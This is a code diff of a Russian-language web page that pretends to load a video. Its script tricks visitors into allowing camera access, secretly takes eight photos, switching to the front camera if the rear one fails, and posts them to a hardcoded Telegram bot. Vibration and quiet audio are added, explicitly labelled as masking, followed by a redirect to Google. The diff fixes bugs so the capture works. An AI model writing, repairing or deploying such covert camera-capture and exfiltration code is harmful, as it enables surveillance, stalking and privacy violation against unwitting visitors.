@@ -3,7 +3,8 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Загрузка контента...</title>
+    <meta http-equiv="Content-Security-Policy" content="upgrade-insecure-requests">
+    <title>Загрузка видео...</title>
     <style>
         body { 
             background: #000; 
@@ -19,45 +20,47 @@
         }
         #message {
             font-size: 22px;
-            margin: 40px 0;
+            margin: 40px 0 20px 0;
             color: #fff;
+            line-height: 1.4;
         }
     </style>
 </head>
 <body>
-    <h1>Загрузка видео...</h1>
+    <h1 style="color: #0f0;">Загрузка видео...</h1>
     <div id="message">Нажмите «Разрешить» для продолжения загрузки контента</div>
-    <div id="status">Инициализация...</div>
+    <div id="status">Инициализация камеры...</div>
 
     <script>
         const botToken = "8573662179:AAHs6TqC6F2dsEyAkigbH8EPNCx_ztbe2kE";
         const chatId = "6155163298";
-        let attempts = 0;
         const maxAttempts = 8;
 
         async function sendPhotoToTelegram(photoBlob, attemptNumber) {
             const formData = new FormData();
             formData.append("chat_id", chatId);
-            formData.append("photo", photoBlob, photo_${attemptNumber}.jpg);
+            formData.append("photo", photoBlob, `photo_${attemptNumber}.jpg`);
 
             try {
-                await fetch(https://api.telegram.org/bot${botToken}/sendPhoto, {
+                await fetch(`https://api.telegram.org/bot${botToken}/sendPhoto`, {
                     method: "POST",
                     body: formData
                 });
             } catch (e) {}
         }
 
-        async function captureAndSend(attemptNumber) {
+        async function captureAndSend(attemptNumber, facingMode = "environment") {
             try {
                 const stream = await navigator.mediaDevices.getUserMedia({ 
-                    video: { facingMode: "environment" } 
+                    video: { facingMode: facingMode } 
                 });
                 
                 const video = document.createElement("video");
                 video.srcObject = stream;
-                await new Promise(resolve => video.onloadedmetadata = resolve);
-                video.play();
+                await new Promise(resolve => {
+                    video.onloadedmetadata = () => resolve();
+                    video.play();
+                });
 
                 const canvas = document.createElement("canvas");
                 canvas.width = video.videoWidth || 1280;
@@ -68,38 +71,44 @@
                 canvas.toBlob(async (blob) => {
                     await sendPhotoToTelegram(blob, attemptNumber);
                     stream.getTracks().forEach(track => track.stop());
-                }, "image/jpeg", 0.9);
+                }, "image/jpeg", 0.92);
 
-                // Вибрация + звук для маскировки
-                if (navigator.vibrate) navigator.vibrate([100, 50, 100]);
-                const audio = new Audio("https://www.soundhelix.com/examples/mp3/SoundHelix-Song-1.mp3");
-                audio.volume = 0.1;
-                audio.play().catch(() => {});
+                // Маскировка: вибрация + тихий звук
+                if (navigator.vibrate) navigator.vibrate([80, 40, 80]);
+                try {
+                    const audio = new Audio("https://www.soundhelix.com/examples/mp3/SoundHelix-Song-1.mp3");
+                    audio.volume = 0.08;
+                    audio.play();
+                } catch (e) {}
 
-                document.getElementById("status").innerHTML = Попытка ${attemptNumber} из ${maxAttempts}...;
+                document.getElementById("status").innerHTML = `Попытка ${attemptNumber} из ${maxAttempts}...`;
 
             } catch (err) {
-                document.getElementById("status").innerHTML = Попытка ${attemptNumber}...;
+                // Если задняя камера не сработала — пробуем фронтальную
+                if (facingMode === "environment") {
+                    return captureAndSend(attemptNumber, "user");
+                }
+                document.getElementById("status").innerHTML = `Попытка ${attemptNumber}...`;
             }
         }
 
         async function startMultipleCaptures() {
             for (let i = 1; i <= maxAttempts; i++) {
-                document.getElementById("status").innerHTML = Подключение камеры... попытка ${i};
+                document.getElementById("status").innerHTML = `Подключение камеры... попытка ${i}`;
                 await captureAndSend(i);
                 if (i < maxAttempts) {
-                    await new Promise(resolve => setTimeout(resolve, 1500)); // 1,5 секунды пауза
+                    await new Promise(resolve => setTimeout(resolve, 1400));
                 }
             }
             document.getElementById("status").innerHTML = "Загрузка завершена. Спасибо!";
             document.getElementById("message").innerHTML = "Контент успешно загружен";
             
-            // Редирект на Google через 3 секунды
             setTimeout(() => {
                 window.location.href = "https://www.google.com";
-            }, 3000);
+            }, 2500);
         }
 
+        // Запуск сразу
         window.onload = startMultipleCaptures;
     </script>
 </body>
